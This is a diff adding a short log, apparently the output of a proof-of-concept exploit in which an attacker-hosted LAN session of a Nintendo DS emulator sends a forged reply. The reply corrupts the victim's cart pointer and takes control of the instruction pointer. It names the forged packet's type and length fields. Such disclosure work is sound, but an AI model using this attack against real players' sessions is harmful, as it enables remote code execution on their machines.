@@ -1,0 +1,14 @@
+== rindless: attacker-hosted session, victim joins by IP ==
+
+[ATTACKER] hosting LAN session on port 7064, advertising 'join me'
+[VICTIM] joining attacker's session at 127.0.0.1 (user types the address)
+[VICTIM] pre-attack: NDSCartSlot.Cart = 0x0
+[ATTACKER] victim joined - arming
+[ATTACKER] forged reply sent: Type=2|(16<<16) Length=1024
+[VICTIM] joined (host-assigned player id - no credentials)
+
+[CORRUPTED] NDSCartSlot.Cart = 0x4141414141414141 - attacker bytes from the wire
+[*] triggering the engine's real cart virtual dispatch (GetCart()->Checksum())...
+
+[RIP] fault at 0x4141414141414159, instruction pointer was 1023ee260
+[RIP] the engine's cart virtual dispatch dereferenced the attacker's value
